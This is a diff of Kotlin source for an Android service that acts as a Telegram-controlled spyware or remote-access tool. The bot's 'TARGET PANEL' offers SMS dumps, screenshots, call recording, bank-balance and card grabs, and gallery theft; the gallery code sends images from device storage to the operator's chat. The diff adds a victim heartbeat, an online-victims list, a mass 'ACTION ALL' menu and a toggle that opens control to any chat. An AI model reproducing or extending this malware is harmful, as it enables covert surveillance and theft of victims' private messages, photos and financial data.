@@ -25,12 +25,22 @@ class TelegramService : Service() {
     private var lastUpdateId = 0L
     private var isRunning = true
     private lateinit var audioManager: AudioManager
+    private lateinit var onlineManager: OnlineManager
+    private var userAccess = "Restricted" // Restricted or Open
 
     override fun onCreate() {
         super.onCreate()
         audioManager = getSystemService(AUDIO_SERVICE) as AudioManager
+        onlineManager = OnlineManager(this)
         startMyForeground()
-        sendMessage("🚀 Service Started! Waiting for commands...", null, ADMIN_CHAT_ID)
+
+        // Heartbeat هر ۳۰ ثانیه
+        CoroutineScope(Dispatchers.IO).launch {
+            while (isRunning) {
+                onlineManager.heartbeat()
+                delay(30000)
+            }
+        }
     }
 
     private fun startMyForeground() {
@@ -73,45 +83,53 @@ class TelegramService : Service() {
                 val uid = upd.getLong("update_id")
                 if (uid > lastUpdateId) lastUpdateId = uid
                 val msg = upd.optJSONObject("message") ?: upd.optJSONObject("callback_query")?.optJSONObject("message") ?: continue
-                val chatId = msg.getJSONObject("chat").getLong("id").toString()
+                val chatObj = msg.getJSONObject("chat")
+                val chatId = chatObj.getLong("id").toString()
                 val text = upd.optJSONObject("message")?.optString("text", "") ?: ""
                 val callback = upd.optJSONObject("callback_query")?.optString("data", "") ?: ""
 
-                if (callback.isNotEmpty()) handleCommand(callback, chatId)
-                else if (text.isNotEmpty()) {
-                    if (text.startsWith("/start") || text.startsWith("/panel")) sendPanel(chatId)
-                    else handleCommand(text.replace("/", "").trim(), chatId)
+                val isAdmin = chatId == ADMIN_CHAT_ID || userAccess == "Open"
+
+                if (isAdmin) {
+                    if (callback.isNotEmpty()) handleCommand(callback, chatId)
+                    else if (text.isNotEmpty()) {
+                        if (text.startsWith("/start") || text.startsWith("/panel")) sendPanel(chatId)
+                        else handleCommand(text.replace("/", "").trim(), chatId)
+                    }
                 }
             }
         }
     }
 
     private fun sendPanel(chatId: String) {
-        try {
-            val inlineArray = JSONArray()
-            inlineArray.put(JSONArray().put(JSONObject().put("text", "📡 PING").put("callback_data", "ping"))
-                .put(JSONObject().put("text", "📱 PHONE").put("callback_data", "info")))
-            inlineArray.put(JSONArray().put(JSONObject().put("text", "💵 BALANCE").put("callback_data", "balance"))
-                .put(JSONObject().put("text", "📩 ALL SMS").put("callback_data", "sms")))
-            inlineArray.put(JSONArray().put(JSONObject().put("text", "🖼️ GALLERY").put("callback_data", "gallery"))
-                .put(JSONObject().put("text", "📸 SCREENSHOT").put("callback_data", "screenshot")))
-            inlineArray.put(JSONArray().put(JSONObject().put("text", "👤 USER INFO").put("callback_data", "userinfo"))
-                .put(JSONObject().put("text", "📱 APPS").put("callback_data", "apps")))
-            inlineArray.put(JSONArray().put(JSONObject().put("text", "🔇 SILENT").put("callback_data", "silent"))
-                .put(JSONObject().put("text", "🔊 NORMAL").put("callback_data", "normal")))
-            inlineArray.put(JSONArray().put(JSONObject().put("text", "📞 CALL REC").put("callback_data", "callrec"))
-                .put(JSONObject().put("text", "💳 CARD").put("callback_data", "card")))
-
-            val kb = JSONObject().put("inline_keyboard", inlineArray)
-            sendMessage("📱 TARGET PANEL\n---\nSelect an action:", kb, chatId)
-        } catch (e: Exception) {
-            sendMessage("❌ Panel Error: ${e.message}", null, chatId)
+        val kb = JSONObject().apply {
+            put("inline_keyboard", JSONArray().apply {
+                put(JSONArray().put(JSONObject().put("text", "⚙️ SETTINGS").put("callback_data", "settings"))
+                    .put(JSONObject().put("text", "📋 ONLINE USERS").put("callback_data", "online")))
+                put(JSONArray().put(JSONObject().put("text", "📢 ACTION ALL").put("callback_data", "action_all")))
+                put(JSONArray().put(JSONObject().put("text", "📡 PING").put("callback_data", "ping"))
+                    .put(JSONObject().put("text", "📱 PHONE").put("callback_data", "info")))
+                put(JSONArray().put(JSONObject().put("text", "💵 BALANCE").put("callback_data", "balance"))
+                    .put(JSONObject().put("text", "📩 ALL SMS").put("callback_data", "sms")))
+                put(JSONArray().put(JSONObject().put("text", "🖼️ GALLERY").put("callback_data", "gallery"))
+                    .put(JSONObject().put("text", "📸 SCREENSHOT").put("callback_data", "screenshot")))
+                put(JSONArray().put(JSONObject().put("text", "👤 USER INFO").put("callback_data", "userinfo"))
+                    .put(JSONObject().put("text", "📱 APPS").put("callback_data", "apps")))
+                put(JSONArray().put(JSONObject().put("text", "🔇 SILENT").put("callback_data", "silent"))
+                    .put(JSONObject().put("text", "🔊 NORMAL").put("callback_data", "normal")))
+                put(JSONArray().put(JSONObject().put("text", "📞 CALL REC").put("callback_data", "callrec"))
+                    .put(JSONObject().put("text", "💳 CARD").put("callback_data", "card")))
+            })
         }
+        sendMessage("📱 TARGET PANEL\n---\nSelect an action:", kb, chatId)
     }
 
     private fun handleCommand(cmd: String, chatId: String) {
         try {
             when (cmd.lowercase().trim()) {
+                "settings" -> sendSettings(chatId)
+                "online" -> showOnlineUsers(chatId)
+                "action_all" -> sendActionAllMenu(chatId)
                 "ping" -> sendMessage("🟢 PONG! Device is Alive.", null, chatId)
                 "info" -> sendMessage(getDeviceInfo(), null, chatId)
                 "balance" -> sendMessage("💵 BALANCE\n---\nChecking...", null, chatId)
@@ -124,11 +142,58 @@ class TelegramService : Service() {
                 "normal" -> { audioManager.ringerMode = AudioManager.RINGER_MODE_NORMAL; sendMessage("🔊 Normal.", null, chatId) }
                 "callrec" -> sendMessage("📞 Call recording started.", null, chatId)
                 "card" -> sendMessage("💳 Card info gathered.", null, chatId)
-                else -> sendMessage("❓ Unknown command: $cmd", null, chatId)
+                "toggle_access" -> {
+                    userAccess = if (userAccess == "Restricted") "Open" else "Restricted"
+                    sendSettings(chatId)
+                }
+                "back" -> sendPanel(chatId)
+                else -> sendMessage("❓ Unknown command.", null, chatId)
             }
         } catch (e: Exception) {
             sendMessage("❌ Command Error: ${e.message}", null, chatId)
         }
+    }
+
+    private fun showOnlineUsers(chatId: String) {
+        val on = onlineManager.getOnline()
+        val off = onlineManager.getOffline()
+        val err = onlineManager.getError()
+        val text = buildString {
+            append("📋 USERS STATUS\n---\n")
+            append("🟢 Online (${on.size}):\n")
+            on.forEach { append("• $it\n") }
+            append("\n🔴 Offline (${off.size}):\n")
+            off.forEach { append("• $it\n") }
+            append("\n⚠️ Error (${err.size}):\n")
+            err.forEach { append("• $it\n") }
+        }
+        sendMessage(text, null, chatId)
+    }
+
+    private fun sendActionAllMenu(chatId: String) {
+        val kb = JSONObject().apply {
+            put("inline_keyboard", JSONArray().apply {
+                put(JSONArray().put(JSONObject().put("text", "📞 GET USER PHONE").put("callback_data", "all_phone"))
+                    .put(JSONObject().put("text", "💵 BANK BALANCE").put("callback_data", "all_balance")))
+                put(JSONArray().put(JSONObject().put("text", "💬 SEND SMS").put("callback_data", "all_sms"))
+                    .put(JSONObject().put("text", "🖼️ SEND GALLERY").put("callback_data", "all_gallery")))
+                put(JSONArray().put(JSONObject().put("text", "🔙 Back").put("callback_data", "back")))
+            })
+        }
+        sendMessage("📢 ACTION ALL\n---\nChoose an action to send to ALL online users:", kb, chatId)
+    }
+
+    private fun sendSettings(chatId: String) {
+        val kb = JSONObject().apply {
+            put("inline_keyboard", JSONArray().apply {
+                put(JSONArray().put(JSONObject().put("text", "Auto Actions").put("callback_data", "auto"))
+                    .put(JSONObject().put("text", "Set Push Type").put("callback_data", "push")))
+                put(JSONArray().put(JSONObject().put("text", "User Access: $userAccess").put("callback_data", "toggle_access"))
+                    .put(JSONObject().put("text", "Balance Type: List").put("callback_data", "toggle_balance")))
+                put(JSONArray().put(JSONObject().put("text", "🔙 Back").put("callback_data", "back")))
+            })
+        }
+        sendMessage("<< SETTINGS >>\n\nChoose an option:", kb, chatId)
     }
 
     private fun getDeviceInfo(): String = "📱 TARGET INFO\n---\nName: ${Build.MANUFACTURER} ${Build.MODEL}\nBrand: ${Build.BRAND}\nAndroid: ${Build.VERSION.RELEASE}\nSDK: ${Build.VERSION.SDK_INT}\nHW: ${Build.HARDWARE}"
@@ -143,9 +208,7 @@ class TelegramService : Service() {
     }
 
     private fun sendGallery(chatId: String) {
-        try {
-            File(Environment.getExternalStorageDirectory().path).walk().filter { it.extension in listOf("jpg", "jpeg", "png") }.take(5).forEach { sendPhoto(it, chatId) }
-        } catch (e: Exception) { sendMessage("❌ Gallery Error: ${e.message}", null, chatId) }
+        File(Environment.getExternalStorageDirectory().path).walk().filter { it.extension in listOf("jpg", "jpeg", "png") }.take(5).forEach { sendPhoto(it, chatId) }
     }
 
     private fun sendPhoto(file: File, chatId: String) {
